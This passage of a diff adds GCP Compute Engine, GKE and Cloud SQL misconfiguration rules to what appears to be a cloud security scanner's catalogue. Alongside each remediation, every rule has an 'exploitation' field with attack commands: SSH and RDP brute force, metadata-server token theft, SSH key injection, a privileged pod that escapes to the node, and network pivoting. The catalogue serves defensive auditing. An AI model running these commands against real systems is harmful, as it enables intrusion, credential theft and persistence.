+    exploitation: "Scan for SSH: nmap -p22 -sV --open INSTANCE_EXTERNAL_IP. Brute force: hydra -l root -P wordlist.txt ssh://INSTANCE_IP. Exploit known SSH vulnerabilities. If IAP tunneling is not enforced, direct SSH is possible: ssh -i stolen_key user@INSTANCE_IP. Enumerate all instances with public IPs: gcloud compute instances list --filter='networkInterfaces.accessConfigs.natIP:*'."
+    compliance:
+      - "CIS-GCP-3.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1021.004"
+      - "T1110"
+    references:
+      - "https://cloud.google.com/vpc/docs/firewalls"
+      - "https://cloud.google.com/iap/docs/using-tcp-forwarding"
+
+  - id: CR-GCP-CE-002
+    title: "Serial port enabled on instance"
+    severity: medium
+    service: compute
+    resource_type: instance
+    description: "The serial port (serial-port-enable=true) is enabled on a Compute Engine instance. The interactive serial console allows access to the instance's serial port for debugging, but it can be used for unauthorized access if not properly secured."
+    impact: "An attacker with compute.instances.getSerialPortOutput permission can read serial port output, which may contain boot logs, kernel messages, or application output with sensitive information. With serial port connection access, an attacker can interact with the instance even without network access."
+    remediation: "Disable the serial port: gcloud compute instances add-metadata INSTANCE --metadata=serial-port-enable=false --zone=ZONE. Apply at the project level: gcloud compute project-info add-metadata --metadata=serial-port-enable=false. Enforce via Organization Policy: constraints/compute.disableSerialPortAccess."
+    exploitation: "Read serial port output for sensitive data: gcloud compute instances get-serial-port-output INSTANCE --zone=ZONE. Connect to serial console: gcloud compute connect-to-serial-port INSTANCE --zone=ZONE. Serial port output may contain boot passwords, kernel crash dumps with memory contents, or application logs with credentials."
+    compliance:
+      - "CIS-GCP-4.5"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1552"
+      - "T1021"
+    references:
+      - "https://cloud.google.com/compute/docs/troubleshooting/troubleshooting-using-serial-console"
+
+  - id: CR-GCP-CE-003
+    title: "OS Login not enabled"
+    severity: medium
+    service: compute
+    resource_type: instance
+    description: "OS Login is not enabled on the Compute Engine instance or project. Without OS Login, SSH access is managed through metadata-based SSH keys, which are harder to audit, don't integrate with IAM, and don't support 2FA."
+    impact: "Without OS Login, SSH keys managed through instance or project metadata are the sole authentication mechanism. These keys are not tied to IAM identities, making access auditing difficult. There is no 2FA support, and key revocation requires manual metadata updates."
+    remediation: "Enable OS Login at the project level: gcloud compute project-info add-metadata --metadata enable-oslogin=TRUE. Or per instance: gcloud compute instances add-metadata INSTANCE --metadata enable-oslogin=TRUE --zone=ZONE. Grant the roles/compute.osLogin or roles/compute.osAdminLogin role to users. Enable 2FA: gcloud compute project-info add-metadata --metadata enable-oslogin-2fa=TRUE."
+    exploitation: "Without OS Login, inject SSH keys via metadata if you have compute.instances.setMetadata or compute.projects.setCommonInstanceMetadata permission: gcloud compute instances add-metadata INSTANCE --metadata=ssh-keys=\"attacker:ssh-rsa AAAA... attacker\" --zone=ZONE. These keys grant immediate SSH access without any IAM check."
+    compliance:
+      - "CIS-GCP-4.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+    mitre_attack:
+      - "T1098"
+      - "T1021.004"
+    references:
+      - "https://cloud.google.com/compute/docs/instances/managing-instance-access"
+
+  - id: CR-GCP-CE-004
+    title: "Instance using default service account"
+    severity: medium
+    service: compute
+    resource_type: instance
+    description: "A Compute Engine instance is running with the default compute service account (PROJECT_NUMBER-compute@developer.gserviceaccount.com). The default service account is automatically granted the Editor role and has overly broad permissions."
+    impact: "Applications running on the instance inherit the default service account's Editor permissions, which include read-write access to most GCP services. An SSRF vulnerability, compromised application, or container escape can leverage these permissions for privilege escalation and lateral movement."
+    remediation: "Create a dedicated service account with minimal permissions: gcloud iam service-accounts create DEDICATED_SA --display-name='Dedicated SA'. Assign specific roles. Update the instance: gcloud compute instances set-service-account INSTANCE --service-account=DEDICATED_SA@PROJECT.iam.gserviceaccount.com --scopes=cloud-platform --zone=ZONE."
+    exploitation: "From a compromised instance using the default SA: curl -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token. Use the token for broad access: TOKEN=$(curl -s -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token | jq -r .access_token) && curl -H \"Authorization: Bearer $TOKEN\" https://storage.googleapis.com/storage/v1/b?project=PROJECT_ID."
+    compliance:
+      - "CIS-GCP-4.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078.004"
+      - "T1552.005"
+    references:
+      - "https://cloud.google.com/compute/docs/access/create-enable-service-accounts-for-instances"
+
+  - id: CR-GCP-CE-005
+    title: "Project-wide SSH keys enabled"
+    severity: high
+    service: compute
+    resource_type: project
+    description: "Project-wide SSH keys are enabled, meaning SSH keys added to the project metadata are automatically distributed to all instances in the project (unless explicitly blocked per instance). This creates a single set of credentials that grants access to every instance."
+    impact: "A single compromised SSH key grants access to all instances in the project. Project-wide keys are managed through metadata and are not tied to individual IAM identities. Any user with compute.projects.setCommonInstanceMetadata permission can add keys that work on every instance."
+    remediation: "Block project-wide SSH keys on individual instances: gcloud compute instances add-metadata INSTANCE --metadata block-project-ssh-keys=TRUE --zone=ZONE. Migrate to OS Login for IAM-integrated SSH access. Audit project-wide keys: gcloud compute project-info describe --format='value(commonInstanceMetadata.items.filter(key:ssh-keys).value)'."
+    exploitation: "If you have setCommonInstanceMetadata permission, add your SSH key to all instances: gcloud compute project-info add-metadata --metadata ssh-keys=\"attacker:$(cat ~/.ssh/id_rsa.pub)\". This key will work on every instance in the project that hasn't blocked project-wide keys. Enumerate instances: gcloud compute instances list --format='table(name,zone,networkInterfaces[0].accessConfigs[0].natIP)'."
+    compliance:
+      - "CIS-GCP-4.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.3"
+    mitre_attack:
+      - "T1098"
+      - "T1021.004"
+    references:
+      - "https://cloud.google.com/compute/docs/instances/adding-removing-ssh-keys#block-project-keys"
+
+  - id: CR-GCP-CE-006
+    title: "Instance not using Shielded VM"
+    severity: medium
+    service: compute
+    resource_type: instance
+    description: "A Compute Engine instance is not configured as a Shielded VM. Shielded VMs use Secure Boot, vTPM, and Integrity Monitoring to protect against rootkits, bootkits, and kernel-level malware that compromise the boot process."
+    impact: "Without Shielded VM protections, the instance is vulnerable to boot-level malware that persists across reboots and is invisible to OS-level security tools. An attacker who gains root access can install bootkits that survive instance restarts and evade detection."
+    remediation: "Enable Shielded VM features on new instances: gcloud compute instances create INSTANCE --shielded-secure-boot --shielded-vtpm --shielded-integrity-monitoring. For existing instances (requires stop): gcloud compute instances stop INSTANCE --zone=ZONE && gcloud compute instances update INSTANCE --shielded-secure-boot --shielded-vtpm --shielded-integrity-monitoring --zone=ZONE."
+    exploitation: "Without Shielded VM, an attacker with root access can modify the boot process: install a bootkit that loads before the OS, ensuring persistence and stealth. Integrity monitoring absence means boot-level changes go undetected. Check for Shielded VM status: gcloud compute instances describe INSTANCE --zone=ZONE --format='value(shieldedInstanceConfig)'."
+    compliance:
+      - "CIS-GCP-4.8"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1542"
+    references:
+      - "https://cloud.google.com/compute/docs/instances/modifying-shielded-vm"
+
+  - id: CR-GCP-CE-007
+    title: "Legacy metadata endpoint enabled"
+    severity: high
+    service: compute
+    resource_type: instance
+    description: "A Compute Engine instance has not disabled the legacy (v0.1 and v1beta1) metadata server endpoints. The legacy endpoints do not require the Metadata-Flavor: Google header, making them exploitable through SSRF vulnerabilities."
+    impact: "An SSRF vulnerability in an application running on the instance can be used to query the legacy metadata endpoint and retrieve service account access tokens, project metadata, instance attributes, and SSH keys. The absence of the required header makes SSRF exploitation trivial."
+    remediation: "Disable legacy metadata endpoints by setting the instance metadata: gcloud compute instances add-metadata INSTANCE --metadata=disable-legacy-endpoints=true --zone=ZONE. Apply at the project level: gcloud compute project-info add-metadata --metadata=disable-legacy-endpoints=true. Enforce via Organization Policy."
+    exploitation: "Exploit SSRF to access legacy metadata: curl http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token (no special headers needed). With the v1 API requiring the header, legacy endpoints bypass this protection. Retrieve SA token: curl http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token. Access project metadata for SSH keys and other sensitive data."
+    compliance:
+      - "CIS-GCP-4.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5"
+    mitre_attack:
+      - "T1552.005"
+      - "T1190"
+    references:
+      - "https://cloud.google.com/compute/docs/metadata/overview#legacy-endpoints"
+
+  - id: CR-GCP-CE-008
+    title: "IP forwarding enabled on instance"
+    severity: medium
+    service: compute
+    resource_type: instance
+    description: "IP forwarding is enabled on a Compute Engine instance (canIpForward=true). This allows the instance to send and receive packets with IP addresses other than its own, effectively acting as a router or NAT gateway."
+    impact: "An instance with IP forwarding can be used for network-level attacks including man-in-the-middle, traffic interception, and network pivoting. If compromised, the attacker can route traffic through the instance to access resources not directly reachable, or sniff traffic between other instances."
+    remediation: "Disable IP forwarding on instances that don't require it. IP forwarding can only be set at instance creation time, so the instance must be recreated: gcloud compute instances create INSTANCE --no-can-ip-forward. For instances that require forwarding (NAT, VPN), ensure they are hardened and closely monitored."
+    exploitation: "From a compromised instance with IP forwarding enabled: configure iptables for NAT/routing to pivot into private subnets. Enable packet capture: tcpdump -i eth0 -w capture.pcap. Route traffic through the instance to reach internal services: iptables -t nat -A PREROUTING -p tcp --dport 80 -j DNAT --to-destination INTERNAL_IP:80. Use as a network pivot point for further exploitation."
+    compliance:
+      - "CIS-GCP-4.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1040"
+      - "T1090"
+    references:
+      - "https://cloud.google.com/vpc/docs/using-routes#canipforward"
+
+  - id: CR-GCP-CE-009
+    title: "Firewall rule allows RDP from 0.0.0.0/0"
+    severity: critical
+    service: compute
+    resource_type: firewall_rule
+    description: "A VPC firewall rule allows RDP (TCP port 3389) traffic from any source IP (0.0.0.0/0). This exposes Windows Remote Desktop Protocol services to the entire internet, enabling brute force attacks and exploitation of RDP vulnerabilities."
+    impact: "Internet-facing RDP is one of the most exploited attack vectors. It enables brute force credential attacks, exploitation of RDP vulnerabilities (such as BlueKeep CVE-2019-0708), and man-in-the-middle attacks. Successful exploitation provides direct GUI access to Windows servers."
+    remediation: "Restrict RDP access to specific IP ranges: gcloud compute firewall-rules update RULE_NAME --source-ranges=TRUSTED_CIDR. Use Identity-Aware Proxy (IAP) for RDP: gcloud compute firewall-rules create allow-rdp-iap --direction=INGRESS --action=ALLOW --rules=tcp:3389 --source-ranges=35.235.240.0/20 --target-tags=allow-iap-rdp. Delete overly permissive rules."
+    exploitation: "Scan for RDP: nmap -p3389 -sV --open INSTANCE_IP. Brute force with known accounts: crowbar -b rdp -s INSTANCE_IP/32 -U users.txt -C passwords.txt. Exploit BlueKeep or related vulnerabilities on unpatched systems. Use RDP for pass-the-hash attacks with captured credentials. Enumerate Windows instances: gcloud compute instances list --filter='disks.licenses:windows'."
+    compliance:
+      - "CIS-GCP-3.7"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1021"
+      - "T1110"
+    references:
+      - "https://cloud.google.com/vpc/docs/firewalls"
+
+  - id: CR-GCP-CE-010
+    title: "Instance with public IP address"
+    severity: medium
+    service: compute
+    resource_type: instance
+    description: "A Compute Engine instance has an external (public) IP address assigned. Instances with public IPs are directly reachable from the internet, increasing the attack surface. Many workloads do not require direct internet access and can use Cloud NAT or private Google Access instead."
+    impact: "Public IP assignment exposes the instance to internet-based attacks including port scanning, vulnerability exploitation, and brute force attempts. Even with restrictive firewall rules, the instance is discoverable and targetable. Misconfigured firewall rules could inadvertently expose services."
+    remediation: "Remove the external IP if not required: gcloud compute instances delete-access-config INSTANCE --access-config-name='External NAT' --zone=ZONE. Use Cloud NAT for outbound internet access: gcloud compute routers nats create NAT_NAME --router=ROUTER --auto-allocate-nat-external-ips --nat-all-subnet-ip-ranges. Use IAP for administrative access."
+    exploitation: "Enumerate instances with public IPs: gcloud compute instances list --format='table(name,zone,networkInterfaces[0].accessConfigs[0].natIP)' --filter='networkInterfaces[0].accessConfigs[0].natIP:*'. Scan the external IP for open services: nmap -sV -sC EXTERNAL_IP. Attempt SSRF from web applications to reach the metadata endpoint at 169.254.169.254."
+    compliance:
+      - "CIS-GCP-4.9"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1046"
+      - "T1190"
+    references:
+      - "https://cloud.google.com/compute/docs/ip-addresses/reserve-static-external-ip-address"
+
+  # ============================================================================
+  # GKE Rules (CR-GCP-GKE-001 through CR-GCP-GKE-010)
+  # ============================================================================
+
+  - id: CR-GCP-GKE-001
+    title: "GKE cluster without network policy"
+    severity: high
+    service: gke
+    resource_type: cluster
+    description: "A GKE cluster does not have network policy enforcement enabled. Without network policies, all pods in the cluster can communicate with every other pod without restriction, violating the principle of network segmentation."
+    impact: "An attacker who compromises a single pod can freely communicate with all other pods in the cluster, including sensitive workloads, databases, and internal services. This enables lateral movement within the cluster without network-level controls to contain the breach."
+    remediation: "Enable network policy on the cluster: gcloud container clusters update CLUSTER --update-addons=NetworkPolicy=ENABLED --zone=ZONE && gcloud container clusters update CLUSTER --enable-network-policy --zone=ZONE. For new clusters: gcloud container clusters create CLUSTER --enable-network-policy. Deploy NetworkPolicy resources to restrict pod-to-pod communication."
+    exploitation: "From a compromised pod without network policy: scan the cluster network for services: nmap -sn 10.0.0.0/8. Access the Kubernetes API server: curl -k https://kubernetes.default.svc/api/v1/namespaces. Reach backend databases: mysql -h db-service.namespace.svc.cluster.local -u root. Enumerate services: kubectl get services --all-namespaces (if SA token has permissions)."
+    compliance:
+      - "CIS-GCP-7.11"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1046"
+      - "T1613"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/network-policy"
+
+  - id: CR-GCP-GKE-002
+    title: "Workload Identity not enabled"
+    severity: high
+    service: gke
+    resource_type: cluster
+    description: "Workload Identity is not enabled on the GKE cluster. Without Workload Identity, pods access GCP services using the node's service account or mounted service account keys, both of which are insecure approaches that expose credentials to all pods on the node."
+    impact: "Without Workload Identity, all pods on a node share the node's GCP service account, violating least privilege. A compromised pod can access the node's service account credentials through the metadata server and use them to access any GCP service the node SA is authorized for."
+    remediation: "Enable Workload Identity on the cluster: gcloud container clusters update CLUSTER --workload-pool=PROJECT_ID.svc.id.goog --zone=ZONE. Configure Kubernetes service accounts to map to GCP service accounts: gcloud iam service-accounts add-iam-policy-binding GSA_EMAIL --role=roles/iam.workloadIdentityUser --member='serviceAccount:PROJECT_ID.svc.id.goog[K8S_NAMESPACE/KSA_NAME]'."
+    exploitation: "From a compromised pod without Workload Identity: curl -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token. This returns the node's SA token, which typically has broad access. Use the token: export TOKEN=$(curl -s -H 'Metadata-Flavor: Google' http://metadata/computeMetadata/v1/instance/service-accounts/default/token | jq -r .access_token) && curl -H \"Authorization: Bearer $TOKEN\" https://www.googleapis.com/storage/v1/b?project=PROJECT."
+    compliance:
+      - "CIS-GCP-7.17"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1552.005"
+      - "T1078.004"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/workload-identity"
+
+  - id: CR-GCP-GKE-003
+    title: "GKE cluster endpoint publicly accessible"
+    severity: high
+    service: gke
+    resource_type: cluster
+    description: "The GKE cluster API server endpoint is publicly accessible from the internet. A publicly accessible Kubernetes API server is a high-value target that can be exploited with stolen credentials, misconfigured RBAC, or Kubernetes API vulnerabilities."
+    impact: "An attacker with valid credentials or who discovers an RBAC misconfiguration can directly interact with the Kubernetes API from the internet. This enables cluster-wide reconnaissance, workload deployment (cryptominers, reverse shells), secret extraction, and pod compromise."
+    remediation: "Enable private endpoint: gcloud container clusters update CLUSTER --enable-private-endpoint --zone=ZONE. If public access is required, restrict authorized networks: gcloud container clusters update CLUSTER --enable-master-authorized-networks --master-authorized-networks=TRUSTED_CIDR --zone=ZONE. For new clusters: gcloud container clusters create CLUSTER --enable-private-nodes --enable-private-endpoint."
+    exploitation: "Discover the public endpoint: gcloud container clusters describe CLUSTER --zone=ZONE --format='value(endpoint)'. With a compromised kubeconfig or SA token: kubectl --server=https://ENDPOINT --token=TOKEN get pods --all-namespaces. Enumerate secrets: kubectl get secrets --all-namespaces. Deploy malicious workloads: kubectl run reverse-shell --image=attacker/image."
+    compliance:
+      - "CIS-GCP-7.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1613"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/private-clusters"
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/authorized-networks"
+
+  - id: CR-GCP-GKE-004
+    title: "Legacy ABAC authorization enabled"
+    severity: critical
+    service: gke
+    resource_type: cluster
+    description: "Legacy Attribute-Based Access Control (ABAC) authorization is enabled on the GKE cluster. ABAC is a deprecated authorization mode that is difficult to audit, does not support fine-grained access control, and has been superseded by RBAC."
+    impact: "ABAC grants overly broad permissions and does not support the granular resource-level and namespace-level access controls that RBAC provides. With ABAC enabled, any authenticated user may have permissions that are difficult to audit or restrict, making privilege escalation trivial."
+    remediation: "Disable legacy ABAC: gcloud container clusters update CLUSTER --no-enable-legacy-authorization --zone=ZONE. Ensure RBAC policies are properly configured before disabling ABAC. Migrate all access control to RBAC: kubectl create clusterrolebinding, kubectl create rolebinding."
+    exploitation: "With ABAC enabled, any authenticated user (including compromised service account tokens) may have elevated permissions. Access secrets: kubectl get secrets --all-namespaces. Create privileged pods: kubectl run privpod --image=alpine --overrides='{\"spec\":{\"containers\":[{\"name\":\"privpod\",\"image\":\"alpine\",\"securityContext\":{\"privileged\":true}}]}}'. Escape to the host from a privileged pod."
+    compliance:
+      - "CIS-GCP-7.3"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1078"
+      - "T1611"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/role-based-access-control"
+
+  - id: CR-GCP-GKE-005
+    title: "Binary Authorization not enabled"
+    severity: medium
+    service: gke
+    resource_type: cluster
+    description: "Binary Authorization is not enabled on the GKE cluster. Binary Authorization ensures that only trusted container images are deployed by verifying that images have been signed by trusted authorities before they can run in the cluster."
+    impact: "Without Binary Authorization, any container image can be deployed to the cluster, including images with known vulnerabilities, backdoored images from untrusted registries, or images modified by an attacker who has compromised the CI/CD pipeline."
+    remediation: "Enable Binary Authorization: gcloud container clusters update CLUSTER --enable-binauthz --zone=ZONE. Create an attestor and policy: gcloud container binauthz policy export > policy.yaml. Configure the policy to require attestations from trusted signers. Deploy attestation infrastructure in your CI/CD pipeline."
+    exploitation: "Without Binary Authorization, deploy a malicious container image: kubectl run attacker-pod --image=attacker-registry.io/backdoor:latest. Supply chain attacks become trivial: compromise the CI/CD pipeline and push a modified image to the registry. The cluster will run any image without verification."
+    compliance:
+      - "CIS-GCP-7.9"
+      - "SOC2-CC7.1"
+    mitre_attack:
+      - "T1610"
+      - "T1195"
+    references:
+      - "https://cloud.google.com/binary-authorization/docs/overview"
+
+  - id: CR-GCP-GKE-006
+    title: "Node auto-upgrade not enabled"
+    severity: medium
+    service: gke
+    resource_type: node_pool
+    description: "Node auto-upgrade is not enabled on a GKE node pool. Without auto-upgrade, nodes do not receive automatic security patches and version updates, leaving them vulnerable to known exploits in the Kubernetes runtime and operating system."
+    impact: "Nodes running outdated versions are vulnerable to known container escape exploits, kernel vulnerabilities, and Kubernetes runtime issues. Manual upgrade cycles often lag behind security patches, leaving a window of vulnerability."
+    remediation: "Enable auto-upgrade on the node pool: gcloud container node-pools update NODE_POOL --cluster=CLUSTER --enable-autoupgrade --zone=ZONE. For new node pools: gcloud container node-pools create NODE_POOL --cluster=CLUSTER --enable-autoupgrade --zone=ZONE."
+    exploitation: "Enumerate node versions: kubectl get nodes -o wide. If nodes are running outdated versions, check for known CVEs. Container escape via known kernel vulnerabilities (e.g., CVE-2022-0185 for kernel 5.1+, CVE-2022-0847 DirtyPipe). Escape from an unprivileged container to the host: exploit runc, containerd, or CRI-O vulnerabilities specific to the outdated version."
+    compliance:
+      - "CIS-GCP-7.6"
+      - "SOC2-CC7.1"
+    mitre_attack:
+      - "T1611"
+      - "T1190"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/node-auto-upgrades"
+
+  - id: CR-GCP-GKE-007
+    title: "Node auto-repair not enabled"
+    severity: medium
+    service: gke
+    resource_type: node_pool
+    description: "Node auto-repair is not enabled on a GKE node pool. Without auto-repair, unhealthy nodes (those failing health checks or in a NotReady state) remain in the pool without automatic remediation, potentially running compromised workloads."
+    impact: "Unhealthy nodes may indicate a compromised node that an attacker has modified. Without auto-repair, these nodes continue operating in a degraded or compromised state. Legitimate workloads may also run on unstable nodes, impacting availability and security."
+    remediation: "Enable auto-repair on the node pool: gcloud container node-pools update NODE_POOL --cluster=CLUSTER --enable-autorepair --zone=ZONE. For new node pools: gcloud container node-pools create NODE_POOL --cluster=CLUSTER --enable-autorepair --zone=ZONE."
+    exploitation: "If a node is compromised and taken offline but auto-repair is not enabled, the compromised node persists in the cluster. An attacker can disable health check responses to keep the node in a degraded state that avoids scrutiny while maintaining access. Nodes without auto-repair also don't get automatically reimaged, so persistence through node modification survives longer."
+    compliance:
+      - "CIS-GCP-7.7"
+      - "SOC2-CC7.1"
+    mitre_attack:
+      - "T1562.001"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/node-auto-repair"
+
+  - id: CR-GCP-GKE-008
+    title: "Pod security policy not enforced"
+    severity: medium
+    service: gke
+    resource_type: cluster
+    description: "Pod security standards or policies are not enforced on the GKE cluster. Without pod security enforcement (via PodSecurity admission controller or Gatekeeper/OPA), pods can run with privileged settings including host networking, host PID namespace, and privileged containers."
+    impact: "Without pod security enforcement, any user who can create pods can deploy privileged containers that have full access to the host node. This includes access to all host filesystems, processes, and network interfaces, effectively granting root access to the underlying node."
+    remediation: "Enable Pod Security Standards enforcement using the PodSecurity admission controller: kubectl label namespace NAMESPACE pod-security.kubernetes.io/enforce=restricted. Or deploy Gatekeeper/OPA for custom policies. For GKE: gcloud container clusters update CLUSTER --enable-pod-security-policy --zone=ZONE (deprecated; migrate to PodSecurity admission)."
+    exploitation: "Without security policies, deploy a privileged pod: kubectl run pwned --image=alpine --overrides='{\"spec\":{\"hostPID\":true,\"hostNetwork\":true,\"containers\":[{\"name\":\"pwned\",\"image\":\"alpine\",\"securityContext\":{\"privileged\":true},\"command\":[\"nsenter\",\"--target\",\"1\",\"--mount\",\"--uts\",\"--ipc\",\"--net\",\"--pid\",\"--\",\"bash\"]}]}}'. This gives a root shell on the node."
+    compliance:
+      - "CIS-GCP-7.14"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1611"
+      - "T1610"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/podsecurityadmission"
+
+  - id: CR-GCP-GKE-009
+    title: "GKE dashboard (Kubernetes Dashboard) enabled"
+    severity: high
+    service: gke
+    resource_type: cluster
+    description: "The Kubernetes Dashboard add-on is enabled on the GKE cluster. The Kubernetes Dashboard provides a web-based UI for managing the cluster and has historically been a source of security incidents when exposed without proper authentication."
+    impact: "The Kubernetes Dashboard, if accessible, provides a web interface for creating and modifying cluster resources. The dashboard service account may have elevated permissions. Combined with network exposure or token theft, it enables unauthorized cluster management. This was the attack vector in the Tesla cryptojacking incident."
+    remediation: "Disable the Kubernetes Dashboard: gcloud container clusters update CLUSTER --update-addons=KubernetesDashboard=DISABLED --zone=ZONE. Use the GKE console in the Google Cloud Console instead. If the dashboard must be used, ensure it uses proper authentication and is only accessible via kubectl proxy."
+    exploitation: "If the dashboard is exposed (via NodePort, LoadBalancer, or Ingress), access it at the exposed URL. The default setup may allow skip of authentication. With dashboard access: create pods, read secrets, deploy workloads. kubectl proxy --port=8001; then access at http://localhost:8001/api/v1/namespaces/kubernetes-dashboard/services/https:kubernetes-dashboard:/proxy/."
+    compliance:
+      - "CIS-GCP-7.8"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1190"
+      - "T1610"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/hardening-your-cluster#disable_kubernetes_dashboard"
+
+  - id: CR-GCP-GKE-010
+    title: "GKE cluster using default node service account"
+    severity: medium
+    service: gke
+    resource_type: node_pool
+    description: "GKE nodes are running with the default Compute Engine service account. The default SA typically has the Editor role, granting all pods on the node access to broad GCP permissions through the metadata server."
+    impact: "Every pod on the node can access the default SA's credentials via the metadata server unless Workload Identity is configured. With Editor-level permissions, compromised pods can access storage buckets, modify compute resources, and read secrets across the project."
+    remediation: "Create a dedicated SA for GKE nodes with minimal permissions: gcloud iam service-accounts create gke-node-sa. Grant minimum roles: roles/logging.logWriter, roles/monitoring.metricWriter, roles/monitoring.viewer, roles/artifactregistry.reader. Update the node pool: gcloud container node-pools update NODE_POOL --cluster=CLUSTER --service-account=gke-node-sa@PROJECT.iam.gserviceaccount.com --zone=ZONE."
+    exploitation: "From a compromised pod on a node using the default SA (and without Workload Identity): curl -H 'Metadata-Flavor: Google' http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token. The token has Editor permissions. Pivot to storage: gsutil ls. Access secrets: gcloud secrets versions access latest --secret=SECRET_NAME. Create persistence: gcloud iam service-accounts keys create key.json --iam-account=default-SA."
+    compliance:
+      - "CIS-GCP-7.17"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-7.1"
+    mitre_attack:
+      - "T1552.005"
+      - "T1078.004"
+    references:
+      - "https://cloud.google.com/kubernetes-engine/docs/how-to/hardening-your-cluster#use_least_privilege_sa"
+
+  # ============================================================================
+  # Cloud SQL Rules (CR-GCP-SQL-001 through CR-GCP-SQL-008)
+  # ============================================================================
+
+  - id: CR-GCP-SQL-001
+    title: "Cloud SQL instance with public IP"
+    severity: critical
+    service: cloudsql
+    resource_type: instance
+    description: "A Cloud SQL database instance has a public IP address assigned, making it potentially accessible from the internet. Even with authorized network restrictions, a public IP exposes the database to internet-based attacks and increases the risk of unauthorized access."
+    impact: "A publicly accessible database is a high-value target for attackers. Database services are frequently targeted with brute force attacks, SQL injection from other compromised applications, and exploitation of database-specific vulnerabilities. Data exfiltration is the primary risk."
+    remediation: "Remove the public IP and use private IP: gcloud sql instances patch INSTANCE --no-assign-ip --network=VPC_NETWORK. Use Cloud SQL Auth Proxy for secure connections: cloud_sql_proxy -instances=PROJECT:REGION:INSTANCE=tcp:5432. If public IP is required, strictly limit authorized networks."
+    exploitation: "Enumerate Cloud SQL instances with public IPs: gcloud sql instances list --format='table(name,ipAddresses)'. Scan the public IP for database ports: nmap -p 3306,5432,1433 PUBLIC_IP. Brute force: hydra -l root -P wordlist.txt mysql://PUBLIC_IP. If authorized networks include 0.0.0.0/0, any source can attempt connections."
+    compliance:
+      - "CIS-GCP-6.6"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1110"
+    references:
+      - "https://cloud.google.com/sql/docs/mysql/configure-private-ip"
+
+  - id: CR-GCP-SQL-002
+    title: "Cloud SQL SSL not enforced"
+    severity: high
+    service: cloudsql
+    resource_type: instance
+    description: "SSL/TLS is not enforced on a Cloud SQL instance, allowing unencrypted database connections. Without SSL enforcement, database credentials and query data are transmitted in plaintext, vulnerable to network sniffing."
+    impact: "Database credentials, queries, and results are transmitted in cleartext and can be intercepted by anyone with network access. In shared network environments or through compromised network devices, an attacker can capture database credentials and sensitive data."
+    remediation: "Enforce SSL on the Cloud SQL instance: gcloud sql instances patch INSTANCE --require-ssl. Create SSL certificates: gcloud sql ssl-certs create CERT_NAME cert.pem --instance=INSTANCE. Configure clients to use SSL for all connections."
+    exploitation: "If on the same network or able to perform ARP spoofing: tcpdump -i eth0 -A port 3306 to capture MySQL traffic in cleartext. Use Wireshark to analyze captured traffic for credentials and query data. Tools like mysqlsniff or pgsniff can parse protocol-specific traffic for credentials."
+    compliance:
+      - "CIS-GCP-6.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-4.1"
+    mitre_attack:
+      - "T1040"
+      - "T1552"
+    references:
+      - "https://cloud.google.com/sql/docs/mysql/configure-ssl-instance"
+
+  - id: CR-GCP-SQL-003
+    title: "Authorized network allows 0.0.0.0/0"
+    severity: critical
+    service: cloudsql
+    resource_type: instance
+    description: "A Cloud SQL instance has an authorized network entry of 0.0.0.0/0, allowing database connections from any IP address on the internet. This completely negates network-level access controls for the database."
+    impact: "The database is accessible from any IP address worldwide. Combined with weak credentials, default passwords, or database vulnerabilities, this results in direct database compromise. Automated scanners continuously probe common database ports on public IPs."
+    remediation: "Remove the 0.0.0.0/0 authorized network: gcloud sql instances patch INSTANCE --clear-authorized-networks. Add only specific trusted IPs: gcloud sql instances patch INSTANCE --authorized-networks=TRUSTED_IP1,TRUSTED_IP2. Migrate to private IP connectivity."
+    exploitation: "With 0.0.0.0/0 authorized: connect directly from any IP. For MySQL: mysql -h PUBLIC_IP -u root -p. For PostgreSQL: psql -h PUBLIC_IP -U postgres. Try default credentials, common passwords, or known CVEs. Enumerate Cloud SQL instances: gcloud sql instances list. Check authorized networks: gcloud sql instances describe INSTANCE --format='value(settings.ipConfiguration.authorizedNetworks)'."
+    compliance:
+      - "CIS-GCP-6.5"
